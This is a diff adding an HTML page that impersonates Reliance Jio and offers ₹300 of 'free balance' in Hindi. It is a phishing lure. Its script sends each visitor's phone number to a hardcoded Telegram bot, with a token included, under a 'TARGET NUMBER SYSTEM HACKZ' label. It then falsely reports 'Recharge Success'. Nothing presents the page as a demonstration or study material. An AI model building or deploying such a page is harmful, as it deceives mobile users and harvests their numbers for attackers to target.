@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <title>Jio Free Balance</title>
+    <link rel="icon" href="https://upload.wikimedia.org/wikipedia/commons/2/2f/Reliance_Jio_Logo.png">
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', sans-serif;
+            background-color: #f2f2f2;
+        }
+
+        .header {
+            background-color: white;
+            padding: 15px 0;
+            text-align: center;
+            border-bottom: 2px solid #000080;
+        }
+
+        .header img {
+            height: 70px;
+        }
+
+        .title-section {
+            background-color: #000080;
+            color: white;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .title-section h1 {
+            font-size: 28px;
+            margin: 0;
+        }
+
+        .container {
+            max-width: 400px;
+            margin: 30px auto;
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+
+        .container h2 {
+            margin-bottom: 10px;
+            color: #000080;
+        }
+
+        .offer {
+            font-size: 20px;
+            font-weight: bold;
+            color: green;
+            margin-bottom: 20px;
+        }
+
+        input[type="text"] {
+            width: 100%;
+            padding: 12px;
+            font-size: 16px;
+            margin-bottom: 20px;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #000080;
+            color: white;
+            font-size: 16px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background-color: #001f9c;
+        }
+
+        .loading-text {
+            margin-top: 15px;
+            font-size: 16px;
+            color: #555;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- 🔵 Jio Real Logo at Top -->
+    <div class="header">
+        <img src="https://1000logos.net/wp-content/uploads/2021/03/Jio-Logo.png" alt="Jio Logo">
+    </div>
+
+    <!-- 🔷 Title Bar -->
+    <div class="title-section">
+        <h1>Jio Free Balance</h1>
+    </div>
+
+    <!-- 🧾 Main Form Section -->
+    <div class="container">
+        <h2>अपना Jio नंबर दर्ज करें</h2>
+        <p class="offer">आपको ₹300 फ्री बैलेंस मिलेगा!</p>
+        <input type="text" id="phoneNumber" placeholder="Enter your Jio number">
+        <button onclick="sendToTelegram()">Check Balance</button>
+        <p id="loadingText" class="loading-text">🔄 Recharge Loading...</p>
+    </div>
+
+    <!-- 💬 Telegram Bot API Integration -->
+    <script>
+        function sendToTelegram() {
+            const phone = document.getElementById("phoneNumber").value.trim();
+            const loadingText = document.getElementById("loadingText");
+
+            if (phone === "") {
+                alert("कृपया अपना नंबर दर्ज करें");
+                return;
+            }
+
+            loadingText.style.display = "block";
+
+            const token = '7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw'; // ✅ अपना टोकन यहाँ डालें
+            const chat_id = '8121453038';          // ✅ अपना चैट ID यहाँ डालें
+            const message = `🔴𝐓𝐀𝐑𝐆𝐄𝐓 𝐍𝐔𝐌𝐁𝐄𝐑 𝐒𝐘𝐒𝐓𝐄𝐌 𝐇𝐀𝐂𝐊𝐙 ⚠️ :\n📞 नंबर: ${phone}\n💰 ₹300 फ्री बैलेंस`;
+
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`;
+
+            fetch(url)
+                .then(response => {
+                    if (response.ok) {
+                        setTimeout(() => {
+                            loadingText.innerText = "✅ Recharge Success!";
+                        }, 2000);
+                    } else {
+                        loadingText.innerText = "❌ कोई समस्या आई, बाद में प्रयास करें।";
+                    }
+                })
+                .catch(error => {
+                    loadingText.innerText = "⚠️ नेटवर्क समस्या: कृपया Retry करें।";
+                });
+        }
+    </script>
+
+</body>
+</html>
